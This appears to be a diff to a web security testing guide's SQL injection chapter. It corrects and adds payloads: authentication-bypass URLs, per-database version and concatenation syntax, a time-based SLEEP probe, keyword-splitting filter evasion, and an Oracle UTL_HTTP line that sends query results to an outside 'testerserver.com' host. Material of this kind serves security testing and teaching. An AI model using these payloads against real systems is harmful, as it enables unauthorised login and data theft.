@@ -135,7 +135,7 @@ The query will be:
 
 If we suppose that the values of the parameters are sent to the server through the GET method, and if the domain of the vulnerable site is `www.example.com`, the request that we'll carry out will be:
 
-`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1&amp;password=1'%20or%20'1'%20=%20'1`
+`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1&password=1'%20or%20'1'%20=%20'1`
 
 After a short analysis, we notice that the query returns a value (or a set of values) because the condition is always true (`OR 1=1`). In this way, the system has authenticated the user without knowing the username and password.
 
@@ -159,7 +159,7 @@ In this way, we'll get the following query:
 
 The request URL will be:
 
-`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))/*&amp;password=foo`
+`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))/*&password=foo`
 
 This may return some values. Sometimes, the authentication code verifies that the number of returned records/results is exactly equal to 1. In the previous examples, this situation would be difficult (in the database there is only one value per user). To get around this problem, it is enough to insert an SQL command that imposes a condition that the number of the returned results must be one (one record returned). To reach this goal, we use the operator `LIMIT <num>`, where `<num>` is the number of the results/records that we want to be returned. Concerning the previous example, the value of the fields Username and Password will be modified as follows:
 
@@ -169,7 +169,7 @@ This may return some values. Sometimes, the authentication code verifies that th
 
 In this way, we create a request like the following:
 
-`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))%20LIMIT%201/*&amp;password=foo`
+`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))%20LIMIT%201/*&password=foo`
 
 #### SELECT Statement
 
@@ -217,7 +217,7 @@ When the testers move to a more advanced SQL injection exploitation they need to
 
 The first way to find out what backend database is used is by observing the error returned by the application. The following are some examples of error messages:
 
-MySql:
+MySQL:
 
 ```html
 You have an error in your SQL syntax; check the manual
@@ -238,9 +238,11 @@ MS SQL Server:
 ```html
 Microsoft SQL Native Client error '80040e14'
 Unclosed quotation mark after the character string
-
-SELECT id, name FROM users WHERE id=1 UNION SELECT 1, @@version limit 1, 1
 ```
+
+One complete UNION SELECT with `@@version` can also help to know the backend database. SQL Server does not support `LIMIT`.
+
+`SELECT id, name FROM users WHERE id=1 UNION SELECT 1, @@version`
 
 PostgreSQL:
 
@@ -249,12 +251,21 @@ Query failed: ERROR: syntax error at or near
 "'" at character 56 in /www/site/test.php on line 121.
 ```
 
+Each database engine returns its version through a different function or view, which can be retrieved with a UNION or error-based injection:
+
+- MySQL: `@@version` or `version()`
+- SQL Server: `@@version`
+- Oracle: `SELECT banner FROM v$version`
+- PostgreSQL: `version()`
+- SQLite: `sqlite_version()`
+
 If there is no error message or a custom error message, the tester can try to inject it into string fields using varying concatenation techniques:
 
-- MySql: ‘test’ + ‘ing’
-- SQL Server: ‘test’ ‘ing’
-- Oracle: ‘test’||’ing’
-- PostgreSQL: ‘test’||’ing’
+- MySQL: `'test' 'ing'` or `CONCAT('test','ing')`
+- SQL Server: `'test'+'ing'`
+- Oracle: `'test'||'ing'`
+- PostgreSQL: `'test'||'ing'`
+- SQLite: `'test'||'ing'`
 
 ### Exploitation Techniques
 
@@ -595,9 +606,11 @@ The malicious request would be (for example, on Oracle):
 
 In this example, the tester is concatenating the value 10 with the result of the function `UTL_INADDR.GET_HOST_NAME`. This Oracle function will try to return the hostname of the parameter passed to it, which is another query, the name of the user. When the database looks for a hostname with the user database name, it will fail and return an error message like:
 
-`ORA-292257: host SCOTT unknown`
+`ORA-29257: host SCOTT unknown`
 
 Then the tester can manipulate the parameter passed to the GET_HOST_NAME() function and the result will be shown in the error message.
+
+Since Oracle Database 11g, `UTL_INADDR` and `UTL_HTTP` can only reach the network if the database user has been granted access through a network access control list (ACL). Without it, the call fails with `ORA-24247: network access denied by access control list (ACL)`. That error still shows that the injected function was executed by an Oracle backend, but the data does not reach the tester through this channel.
 
 #### Out-of-Band Exploitation Technique
 
@@ -613,7 +626,7 @@ Consider also the request to a script that executes the query above:
 
 The malicious request would be:
 
-`https://www.example.com/product.php?id=10||UTL_HTTP.request('testerserver.com:80'||(SELECT user FROM DUAL)--`
+`https://www.example.com/product.php?id=10||UTL_HTTP.request('testerserver.com:80/'||(SELECT user FROM DUAL))--`
 
 In this example, the tester is concatenating the value 10 with the result of the function `UTL_HTTP.request`. This Oracle function will try to connect to `testerserver` and make an HTTP GET request containing the return from the query `SELECT user FROM DUAL`. The tester can set up a web server (e.g. Apache) or use the Netcat tool:
 
@@ -637,11 +650,11 @@ Consider also the request to a script that executes the query above:
 
 `https://www.example.com/product.php?id=10`
 
-The malicious request would be (e.g. MySql 5.x):
+The malicious request would be (for example, on MySQL 8.x):
 
-`https://www.example.com/product.php?id=10 AND IF(version() like '5%', sleep(10), 'false'))--`
+`https://www.example.com/product.php?id=10 AND IF(version() LIKE '8%', SLEEP(10), 0)-- -`
 
-In this example the tester is checking whether the MySql version is 5.x or not, making the server to delay the answer by 10 seconds. The tester can increase the delay time and monitor the responses. The tester also doesn’t need to wait for the response. Sometimes he can set a very high value (e.g. 100) and cancel the request after some seconds.
+In this example the tester is checking whether the MySQL version is 8.x or not, making the server to delay the answer by 10 seconds. The tester can increase the delay time and monitor the responses. The tester also doesn’t need to wait for the response. Sometimes he can set a very high value (e.g. 100) and cancel the request after some seconds.
 
 #### Stored Procedure Injection
 
@@ -655,7 +668,7 @@ As
 Declare @sqlstring varchar(250)
 Set @sqlstring  = '
 Select 1 from users
-Where username = ' + @username + ' and passwd = ' + @passwd
+Where username = ''' + @username + ''' and passwd = ''' + @passwd + ''''
 exec(@sqlstring)
 Go
 ```
@@ -663,7 +676,7 @@ Go
 User input:
 
 ```sql
-anyusername or 1=1'
+anyuser' or 1=1--
 anypassword
 ```
 
@@ -792,12 +805,12 @@ Declare the SQL injection statement into a variable and execute it.
 
 For example, the SQL injection statement below
 
-`Union Select password`
+`SELECT password FROM Users`
 
 Define the SQL statement into the variable `SQLivar`
 
 ```sql
-; declare @SQLivar nvarchar(80); set @myvar = N'UNI' + N'ON' + N' SELECT' + N'password');
+; DECLARE @SQLivar nvarchar(80); SET @SQLivar = N'SEL' + N'ECT password FROM Users';
 EXEC(@SQLivar)
 ```
 
@@ -805,9 +818,9 @@ EXEC(@SQLivar)
 
 ```sql
 OR 'SQLi' = 'SQL'+'i'
-OR 'SQLi' &gt; 'S'
-or 20 &gt; 1
-OR 2 between 3 and 1
+OR 'SQLi' > 'S'
+or 20 > 1
+OR 2 between 1 and 3
 OR 'SQLi' = N'SQLi'
 1 and 1 = 1
 1 || 1 = 1
